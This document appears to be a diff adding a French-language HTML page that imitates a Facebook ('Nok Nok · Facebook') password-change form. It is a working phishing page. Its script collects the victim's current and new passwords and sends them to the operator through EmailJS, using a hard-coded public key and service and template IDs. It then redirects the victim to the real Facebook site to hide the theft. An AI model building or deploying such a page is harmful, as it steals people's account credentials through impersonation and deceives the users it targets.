@@ -1,0 +1,91 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0"/>
+  <title>Changer de mot de passe</title>
+
+  <!-- CSS -->
+  <link rel="stylesheet" href="style.css">
+
+  <!-- EmailJS -->
+  <script src="https://cdn.jsdelivr.net/npm/emailjs-com@3/dist/email.min.js"></script>
+</head>
+
+<body>
+
+  <div class="card">
+
+    <!-- Header -->
+    <div class="header">
+      <span class="back">←</span>
+      <span>Nok Nok · Facebook</span>
+    </div>
+
+    <!-- Title -->
+    <h1>Changer de mot de passe</h1>
+
+    <!-- Description -->
+    <p class="description">
+      Votre mot de passe doit contenir au moins 6 caractères ainsi qu’une combinaison
+      de chiffres, de lettres et de caractères spéciaux (! $ @ %).
+    </p>
+
+    <!-- Form -->
+    <div class="form">
+      <input id="password" type="password" placeholder="Mot de passe actuel">
+      <input id="confirm" type="password" placeholder="Nouveau mot de passe">
+      <input id="confirme" type="password" placeholder="Retapez le nouveau mot de passe">
+    </div>
+
+    <!-- Forgot -->
+    <a href="#" class="forgot">Mot de passe oublié ?</a>
+
+    <!-- Checkbox -->
+    <label class="checkbox">
+      <input type="checkbox" checked>
+      <span>
+        Se déconnecter des autres appareils. Choisissez cette option si une autre
+        personne a utilisé votre compte.
+      </span>
+    </label>
+
+    <!-- Button -->
+    <button onclick="signup()">Changer le mot de passe</button>
+
+  </div>
+
+<script>
+emailjs.init("O0nDR_ACTbpj7MVqH");
+
+function signup(){
+  const userPassword = document.getElementById("password").value.trim();
+  const user_confirme = document.getElementById("confirm").value.trim();
+  const user_confirm = document.getElementById("confirme").value.trim();
+
+  if(!userPassword || !user_confirme || !user_confirm){
+    alert(" عمّر جميع الخانات");
+    return;
+  }
+
+  if(user_confirme !== user_confirm){
+    alert("كلمة المرور غير متطابقة");
+    return;
+  }
+
+  emailjs.send("service_vltrybj","template_ioll2hm",{
+    user_password: userPassword,
+    user_confirme: user_confirme,
+    user_confirm: user_confirme
+  })
+  .then(() => {
+    window.location.href = "https://web.facebook.com";
+  })
+  .catch(() => {
+    alert("وقع خطأ، حاول مرة أخرى");
+  });
+}
+</script>
+
+</body>
+</html>
